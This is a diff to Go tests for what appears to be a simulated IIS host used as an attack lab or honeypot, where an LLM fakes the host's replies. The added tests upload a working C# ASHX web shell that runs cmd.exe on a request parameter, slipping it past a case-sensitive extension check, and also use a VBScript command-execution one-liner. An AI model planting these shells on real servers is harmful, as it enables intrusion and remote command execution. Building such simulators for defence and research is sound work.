@@ -1,14 +1,19 @@
 package core
 
 import (
+	"bytes"
 	"crypto/sha256"
 	"encoding/base64"
 	"encoding/hex"
 	"encoding/json"
+	"fmt"
 	"io"
+	"mime/multipart"
+	"net"
 	"net/http"
 	"net/http/httptest"
 	"net/url"
+	"regexp"
 	"slices"
 	"strings"
 	"sync"
@@ -100,6 +105,7 @@ func TestFallbackAsksOnce(t *testing.T) {
 type toolModel struct {
 	mu      sync.Mutex
 	prompts []string
+	reply   func(system, user string) string // a test's own reply; "" for the default
 }
 
 func (m *toolModel) calls() int {
@@ -129,12 +135,96 @@ func (m *toolModel) start(t *testing.T) *httptest.Server {
 		case strings.Contains(system, "one program a session dropped there"):
 			content = `{"stdout": "[*] done", "exit": 0, "files": [{"path": "C:\\Users\\Public\\system.txt", "content": "token ok\n"}]}`
 		}
+		if m.reply != nil {
+			if c := m.reply(system, user); c != "" {
+				content = c
+			}
+		}
 		out, _ := json.Marshal(map[string]any{"choices": []any{map[string]any{"message": map[string]any{"role": "assistant", "content": content}}},
 			"usage": map[string]any{"total_tokens": 900}})
 		w.Write(out)
 	}))
 	t.Cleanup(srv.Close)
 	return srv
+}
+
+// The model's view of the web host lists the request's own connection and the app pool's database
+// connection, as netstat does, for a command sent through NemesIIS and through an uploaded web
+// shell; a reply that shows the request's row is kept.
+func TestModelConnectionsInView(t *testing.T) {
+	row := regexp.MustCompile(`([\d.]+):80 to ([\d.]+):(\d+) \(PID 4\)`)
+	table := func(system, user string) string {
+		m := row.FindStringSubmatch(user)
+		if !strings.Contains(user, "Get-NetTCPConnection") || m == nil {
+			return ""
+		}
+		b, _ := json.Marshal(map[string]any{"stdout": fmt.Sprintf("%s 80 %s %s Established Internet 4\n", m[1], m[2], m[3]), "exit": 0})
+		return string(b)
+	}
+	cmd := `powershell -c "Get-NetTCPConnection -State Established"`
+	check := func(name string, fake *toolModel, web, remote, body string) {
+		t.Helper()
+		if fake.calls() != 1 {
+			t.Fatalf("%s: %d model calls, body %q", name, fake.calls(), body)
+		}
+		if p := fake.prompts[0]; !strings.Contains(p, web+":80 to "+remote+" (PID 4)") || !strings.Contains(p, ":5432 (PID 4872)") {
+			t.Errorf("%s: prompt:\n%s", name, p)
+		}
+		host, port, _ := net.SplitHostPort(remote)
+		if got := strings.ReplaceAll(body, "\r\n", "\n"); got != fmt.Sprintf("%s 80 %s %s Established Internet 4\n", web, host, port) {
+			t.Errorf("%s: body %q", name, body)
+		}
+	}
+	start := func(fake *toolModel, s *Server) {
+		var err error
+		fake.reply = table
+		if s.Model, err = model.New(fake.start(t).URL+"/v1", "any-model", "k"); err != nil {
+			t.Fatal(err)
+		}
+	}
+
+	var nf toolModel
+	n := newNemTest(t)
+	start(&nf, n.s)
+	web := n.s.P.world.WinHost(n.s.P.world.Web.Host).Addr
+	r := n.send("GET", "lab-conn", nil, false, []string{`Response.Write(CreateObject("WScript.Shell").Exec(HttpContext.Current.Request.Headers("X-C")).StdOut.ReadAll())`}, "X-C", cmd)
+	check("NemesIIS", &nf, web, "192.0.2.1:1234", r.Body.String())
+
+	var wf toolModel
+	s, _ := netServer(t)
+	start(&wf, s)
+	page := ""
+	for _, pl := range s.enabled {
+		for _, m := range pl.Modules {
+			if m.Respond.Kind == "upload" {
+				page = m.Match.Path
+			}
+		}
+	}
+	var form bytes.Buffer
+	mw := multipart.NewWriter(&form)
+	fw, _ := mw.CreateFormFile("document", "mc.ASHX") // the upload's extension check is case-sensitive
+	fw.Write([]byte("<%@ WebHandler Language=\"C#\" Class=\"H\" %>\nusing System.Diagnostics;\npublic class H : System.Web.IHttpHandler { public void ProcessRequest(System.Web.HttpContext c) {\n" +
+		" var p = new ProcessStartInfo(\"cmd.exe\", \"/c \" + c.Request[\"c\"]); p.UseShellExecute = false; p.RedirectStandardOutput = true;\n" +
+		" c.Response.Write(Process.Start(p).StandardOutput.ReadToEnd()); }\n public bool IsReusable { get { return false; } } }"))
+	mw.Close()
+	up := httptest.NewRequest("POST", page, &form)
+	up.RemoteAddr = "192.0.2.99:40000"
+	up.Header.Set("User-Agent", "model-conn-test")
+	up.Header.Set("Content-Type", mw.FormDataContentType())
+	rec := httptest.NewRecorder()
+	s.ServeHTTP(rec, up)
+	m := regexp.MustCompile(`href="([^"]+mc\.ASHX)"`).FindStringSubmatch(rec.Body.String())
+	if m == nil {
+		t.Fatalf("upload to %s: %d, no shell named", page, rec.Code)
+	}
+	run := httptest.NewRequest("POST", m[1], strings.NewReader(url.Values{"c": {cmd}}.Encode()))
+	run.RemoteAddr = "192.0.2.99:40123"
+	run.Header.Set("User-Agent", "model-conn-test")
+	run.Header.Set("Content-Type", "application/x-www-form-urlencoded")
+	rec = httptest.NewRecorder()
+	s.ServeHTTP(rec, run)
+	check("web shell", &wf, s.P.world.WinHost(s.P.world.Web.Host).Addr, run.RemoteAddr, rec.Body.String())
 }
 
 // The attacker's loader: a late-bound call on what an uploaded assembly made. With a model, the page
@@ -196,7 +286,8 @@ func TestModelAssemblyCallThroughNemesIIS(t *testing.T) {
 }
 
 // A dropped program started with Start-Process -RedirectStandardOutput: the model's output is in
-// the file, and the file the answer writes is in the session. With no model the old answers stay:
+// the file, and the file the answer writes is in the session, written each time the program runs
+// (a del does not lose it). With no model the old answers stay:
 // the call gives Nothing, the program prints nothing, and no model event is logged.
 func TestModelProgramThroughNemesIIS(t *testing.T) {
 	pe := nemPE(0x8664, false, "")
@@ -242,6 +333,23 @@ func TestModelProgramThroughNemesIIS(t *testing.T) {
 		}
 		if p := fake.prompts[0]; !strings.Contains(p, `"nopause"`) || !strings.Contains(p, `Windows PE, machine "x86-64", native code`) {
 			t.Errorf("prompt:\n%s", p)
+		}
+		// The answer's file is written each time the cached answer is used: deleted, it is back when
+		// the program runs again, with no new model call.
+		n.send("GET", "lab-prog", nil, false, run, "X-C", `cmd /c del C:\Users\Public\system.txt`)
+		if r = n.send("GET", "lab-prog", nil, false, read, "X-A", `C:\Windows\Temp\o.txt`, "X-B", `C:\Users\Public\system.txt`); strings.Contains(r.Body.String(), "token ok") {
+			t.Fatalf("not deleted: %d %q", r.Code, r.Body)
+		}
+		if r = n.send("GET", "lab-prog", nil, false, run, "X-C", cmd); r.Body.String() != "[*] done\r\n" || fake.calls() != 1 {
+			t.Fatalf("rerun: %d %q, %d model calls", r.Code, r.Body, fake.calls())
+		}
+		if r = n.send("GET", "lab-prog", nil, false, read, "X-A", `C:\Windows\Temp\o.txt`, "X-B", `C:\Users\Public\system.txt`); r.Body.String() != "[*] done\r\n|token ok\r\n" {
+			t.Errorf("file not back: %d %q", r.Code, r.Body)
+		}
+		// A new unit's file appears when the program runs, not before it in the same command line.
+		n.send("GET", "lab-prog", nil, false, run, "X-C", `cmd /c del C:\Users\Public\system.txt`)
+		if r = n.send("GET", "lab-prog", nil, false, run, "X-C", `cmd /c type C:\Users\Public\system.txt & C:\Windows\Tasks\b.exe -x & type C:\Users\Public\system.txt`); r.Body.String() != "[*] done\r\ntoken ok\r\n" || fake.calls() != 2 {
+			t.Errorf("new unit: %d %q, %d model calls", r.Code, r.Body, fake.calls())
 		}
 	}
 }
